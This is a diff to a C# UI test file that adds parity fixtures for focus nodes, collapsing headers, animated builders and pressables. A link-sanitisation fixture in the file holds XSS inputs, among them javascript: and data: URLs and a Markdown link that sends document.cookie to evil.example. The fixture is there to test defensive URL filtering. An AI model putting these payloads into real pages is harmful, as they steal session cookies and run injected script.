@@ -139,8 +139,19 @@ public class ComponentParityFixtureTests
         ("listener", new Listener(new Box(new BoxStyle { Width = SizeValue.Fill, Height = 40 })), NoPresses),
         ("listener-opaque", new Listener(new Box(new BoxStyle { Height = 40 })) { Behavior = HitTestBehavior.Opaque }, NoPresses),
         ("listener-translucent", new Listener(new Box(new BoxStyle { Height = 40 })) { Behavior = HitTestBehavior.Translucent }, NoPresses),
+        // A listener that holds the pointer for a drag carries the mark the pointer controller reads (#1664).
+        ("listener-holds", new Listener(new Box(new BoxStyle { Height = 40 })) { HoldsPointer = true }, NoPresses),
         // Gestures of the app's own (#1563): the same transparent div, its child's box being its box, on both producers.
         ("raw-gesture-detector", new RawGestureDetector(new Box(new BoxStyle { Width = SizeValue.Fill, Height = 40 }), []), NoPresses),
+        // The focus of a subtree (#1897): a transparent div marked for the focus manager's driver, with the event it is
+        // asked for its node through, declared by the server and attached by the client. Around a box that holds no
+        // control the host is a stop of its own; around a control it is none.
+        ("focus", new Focus(new Box(new BoxStyle { Width = SizeValue.Fill, Height = 40 })), NoPresses),
+        ("focus-around-a-control", new Focus(new Pressable(new Box(new BoxStyle { Width = 40, Height = 40 }), () => { })), NoPresses),
+        ("focus-scope", new FocusScope(new Box(new BoxStyle { Width = SizeValue.Fill, Height = 40 })), NoPresses),
+        // A node that may not take the focus around no control is no stop: a press would focus a host with a tabindex.
+        ("focus-that-may-not-take-the-focus",
+            new Focus(new Box(new BoxStyle { Width = SizeValue.Fill, Height = 40 }), canRequestFocus: false), NoPresses),
         // A subtree faded along a gradient (#1938): the one wrapper with its mask-image, for each kind and each
         // size of an ellipse, a single stop (written twice), stops CSS moves up (written resolved), a hard step,
         // and a Fill child whose 100% and cap the wrapper carries. The strings are written by the server's OpacityGradientCss
@@ -164,11 +175,9 @@ public class ComponentParityFixtureTests
             new Box(new BoxStyle { Width = 120, Height = 80 })), NoPresses),
         ("opacity-mask-hard-step", new OpacityMask(new LinearOpacityGradient(200.5f, [new(0, 1), new(0.5f, 0.75f), new(0.5f, 0.25f), new(1, 0)]),
             new Box(new BoxStyle { Width = 120, Height = 80 })), NoPresses),
-        ("anchored-at", new Anchored(new Box(new BoxStyle { Width = 200, Height = 40 }), new Box(new BoxStyle { Width = 120, Height = 80 }))
-        {
-            At = new Point(120, 30),
-            Open = true,
-        }, NoPresses),
+        ("anchored-at", new Anchored(new Box(new BoxStyle { Width = 200, Height = 40 }), new Box(new BoxStyle { Width = 120, Height = 80 }),
+            at: new Point(120, 30),
+            open: true), NoPresses),
         // A pinned header's scrolled diff with every member (#506), through the builder a box's
         // states use, over the header's base, whose border is its bottom edge.
         ("pinned-scrolled", new Pinned(new Box(new BoxStyle { Height = 40 }))
@@ -196,6 +205,14 @@ public class ComponentParityFixtureTests
                 Scrolled = new StyleDiff { Background = Theme.Surface },
                 Hover = new StyleDiff { Background = Theme.SurfaceHighlight },
             }))), NoPresses),
+        // A header that COLLAPSES (#1558): it pins above its offset by what it gives up, and carries the extent for the
+        // runtime to publish the fraction by.
+        ("pinned-collapsing", new Pinned(new Box(new BoxStyle { Height = 200 }), 56) { CollapseExtent = 144 }, NoPresses),
+        // The boxes inside a header that COLLAPSES blend into their collapsed look (#1558): every member the diff can
+        // name, interpolated on the header's fraction from the box's resting value, beside a hover on the same fill.
+        // Simulated, a member the shown state sets is the state's, and the collapse leaves it be.
+        ("header-collapsed-boxes", CollapsedBoxes(simulated: false), NoPresses),
+        ("header-collapsed-boxes-simulated", CollapsedBoxes(simulated: true), NoPresses),
         // The same builder writes a hover border along the edges the box draws, and a width alone
         // in the base's colour, as Photon draws them (#506).
         ("box-hover-border-edge", new Box(new BoxStyle
@@ -209,8 +226,16 @@ public class ComponentParityFixtureTests
         ("pressable-through-wrappers", Stack(Space.S2,
             new Pressable(new InView(LiftCard(), _ => { }), () => { }),
             new Pressable(new AdaptiveNode(LiftCard(), medium: LiftCard()), () => { }),
-            new Pressable(new Image("/light.png", 40, 40, label: "logo") { DarkSource = "/dark.png" }, () => { })),
+            new Pressable(new Image("/light.png", 40, 40, label: "logo", darkSource: "/dark.png"), () => { })),
             NoPresses),
+        // A value that moves (#1559): the child built for the value the node appears at, in a wrapper that
+        // draws no box, and a control around it reads the fill and the cap of what it built.
+        ("animated-builder", new AnimatedBuilder(1,
+            value => new Text(value == 0 ? "at start" : "after", TypeRole.BodyM, Theme.TextPrimary), from: 0), NoPresses),
+        ("pressable-through-animated-builder",
+            new Pressable(new AnimatedBuilder(1, _ => LiftCard(), from: 0), () => { }), NoPresses),
+        ("pressable-around-capped-animated-builder", new Pressable(new AnimatedBuilder(1,
+            _ => new Box(new BoxStyle { Width = SizeValue.Fill, MaxWidth = 640, Height = 40 }), from: 0), () => { }), NoPresses),
         // A state that leaves nothing to draw writes the ring's slot alone: a hover that sets the
         // elevation to 0 over a box whose only shadow was its elevation.
         ("box-hover-drops-shadow", new Box(new BoxStyle
@@ -267,6 +292,23 @@ public class ComponentParityFixtureTests
         ("pagination", new Pagination(5, 2), NoPresses),
         ("page-indicator", new PageIndicator(4, 1), NoPresses),
         ("tooltip", new Tooltip(new Text("hover", TypeRole.BodyM, Theme.TextPrimary), "the tip"), NoPresses),
+        // A pressable around one button is that button (#2319), and both producers put on it what is said of the
+        // pressable: a tooltip's description, the wrapper being no stop; never a label with no words over the button's
+        // own; and nothing for a link, which a pressable does not lend itself to.
+        ("tooltip-around-a-lent-pressable", new Tooltip(
+            new Pressable(new IconButton(new Icon(Icons.Info), "Help"), () => { }), "Opens the help"), NoPresses),
+        ("pressable-with-an-empty-label-around-a-button",
+            new Pressable(new IconButton(new Icon(Icons.Info), "Help"), () => { }) { Label = "" }, NoPresses),
+        ("pressable-around-a-link", new Pressable(
+            new Link("/help", new Icon(Icons.Info)), () => { }) { Label = "Help" }, NoPresses),
+        ("pressable-around-a-pressable-around-a-link", new Pressable(
+            new Pressable(new Link("/help", new Icon(Icons.Info)), () => { }), () => { }) { Label = "Open" }, NoPresses),
+        ("pressable-around-a-yielded-checkbox", new Pressable(
+            new Pressable(new Link("/help", new Icon(Icons.Info)), () => { }) { Role = PressableRole.Checkbox },
+            () => { }) { Label = "Open" }, NoPresses),
+        ("pressable-around-a-disabled-yielded-pressable", new Pressable(
+            new Pressable(new Link("/help", new Icon(Icons.Info)), () => { }) { Disabled = true },
+            () => { }) { Label = "Open" }, NoPresses),
         // A message the markup escapes (#1613): the server hashes the words as they are, never as escaped, so its id is the browser's.
         ("tooltip-escaped-message", new Tooltip(new Text("save", TypeRole.BodyM, Theme.TextPrimary), "Save & close <now>"), NoPresses),
         // Two tooltips whose messages are components (#1613): the id hashes the words of the LOWERED panel, which a
@@ -444,7 +486,8 @@ public class ComponentParityFixtureTests
         // takes no id.
         ("layer-titled-by-its-part", new Overlay(Stack(8,
             new LabelPart(new Text("Rename file", TypeRole.Title, Theme.TextPrimary)),
-            new Text("The name is shared.", TypeRole.BodyM, Theme.TextPrimary))) { Label = "Settings" }, NoPresses),
+            new Text("The name is shared.", TypeRole.BodyM, Theme.TextPrimary)),
+            label: "Settings"), NoPresses),
         ("part-outside-every-layer", new LabelPart(new Text("Orders", TypeRole.BodyM, Theme.TextPrimary)), NoPresses),
         // A part inside a part is words of the outer one, so the layer lists the outer part alone.
         ("layer-titled-by-a-part-inside-a-part", new Overlay(new LabelPart(Line(false,
@@ -454,7 +497,7 @@ public class ComponentParityFixtureTests
         // group named by its part, and a checkbox named by the part beside it.
         ("field-named-and-described-by-its-parts", Stack(8,
             new LabelPart(new Text("Email", TypeRole.Label, Theme.TextPrimary)),
-            new TextEntry("", _ => { }) { Description = "Required" },
+            new TextEntry("", _ => { }, description: "Required"),
             new DescriptionPart(new Text("We never share it.", TypeRole.Caption, Theme.TextPrimary))), NoPresses),
         ("group-named-by-its-part", new Group(Stack(8,
             new LabelPart(new Text("Shipping", TypeRole.Title, Theme.TextPrimary)),
@@ -532,18 +575,15 @@ public class ComponentParityFixtureTests
             new Link("javascript:alert(1)", new Text("script", TypeRole.BodyM, Theme.TextPrimary)),
             new Link(" JaVa\tScRiPt:alert(1)", new Text("folded", TypeRole.BodyM, Theme.TextPrimary)),
             new Link("mailto:team@example.com", new Text("mail", TypeRole.BodyM, Theme.TextPrimary)),
-            new Text("", TypeRole.BodyM, Theme.TextPrimary)
-            {
-                Spans =
-                [
+            new Text("", TypeRole.BodyM, Theme.TextPrimary,
+                spans: [
                     new TextRun("data") { Destination = "data:text/html,<script>alert(1)</script>" },
                     new TextRun("vb") { Destination = "VBSCRIPT:msgbox" },
                     new TextRun("call") { Destination = "tel:+351210000000" },
                     new TextRun("web") { Destination = "HTTPS://example.com" },
                     new TextRun("here") { Destination = "#top" },
                     new TextRun("next") { Destination = "docs/next?page=2" },
-                ],
-            },
+                ]),
             new Markdown("[click](javascript:location='//evil.example/?'+document.cookie) and [docs](https://example.com/docs)")),
             NoPresses),
 
@@ -553,18 +593,15 @@ public class ComponentParityFixtureTests
         ("links-in-portuguese", Stack(Space.S2,
             new Link("/", new Text("home", TypeRole.BodyM, Theme.TextPrimary)),
             new Link("//cdn.example.com/x", new Text("cdn", TypeRole.BodyM, Theme.TextPrimary)),
-            new Text("", TypeRole.BodyM, Theme.TextPrimary)
-            {
-                Spans =
-                [
+            new Text("", TypeRole.BodyM, Theme.TextPrimary,
+                spans: [
                     new TextRun("Read the "),
                     new TextRun("terms") { Destination = "/terms" },
                     new TextRun(", the "),
                     new TextRun("docs") { Destination = "https://example.com/docs" },
                     new TextRun(" and the "),
                     new TextRun("cdn") { Destination = "//cdn.example.com/x" },
-                ],
-            }), NoPresses),
+                ])), NoPresses),
 
         // A ZERO WEIGHT (#680): the server raised it to 1 while the twin wrote the zero, so the two
         // disagreed about whether the item grows. At a basis it keeps the basis; without one it
@@ -638,6 +675,34 @@ public class ComponentParityFixtureTests
 
     /// <summary>The card of the hover-lift cases: every shadow part, a pattern layer and a resting
     /// transform at its base, and a hover and a focus that change each of them.</summary>
+    /// <summary>A collapsing header over two boxes: one that names every member a collapsed look can, over a resting
+    /// look of its own and a transition that must leave the named members out, and a fill with a hover.</summary>
+    private static VisualNode CollapsedBoxes(bool simulated)
+    {
+        VisualNode header = new Pinned(Stack(0,
+            new Box(new BoxStyle
+            {
+                Width = 96, Height = 96, Opacity = 0.8f, Background = Theme.Surface,
+                Transition = new TransitionSpec(StyleChannels.Colors | StyleChannels.Opacity | StyleChannels.Transform),
+                Shadows = [new ShadowSpec(2, 4, 0, Theme.Border)],
+                Scrolled = new StyleDiff { Opacity = 0.3f },
+                Collapsed = new StyleDiff
+                {
+                    Opacity = 0, Background = Theme.SurfaceSubtle, Foreground = Theme.TextPrimary,
+                    BorderColor = Theme.Border, BackdropBlur = 12,
+                    Transform = Transform2D.Translate(0, -8) with { RotationDegrees = 90, ScaleX = 0.5f, ScaleY = 0.5f },
+                    Shadows = [new ShadowSpec(4, 8, 0, Theme.FocusRing), new ShadowSpec(1, 2, 3, Theme.Border)],
+                },
+            }),
+            new Box(new BoxStyle
+            {
+                Width = 80, Height = 32, Background = Theme.SurfaceSubtle,
+                Collapsed = new StyleDiff { Background = Theme.Surface, Elevation = 2 },
+                Hover = new StyleDiff { Background = Theme.SurfaceHighlight },
+            }))) { CollapseExtent = 144 };
+        return simulated ? new Simulated(SimulatedState.Hovered, header) : header;
+    }
+
     private static Box HoverLift() => new(new BoxStyle
     {
         Width = 40,
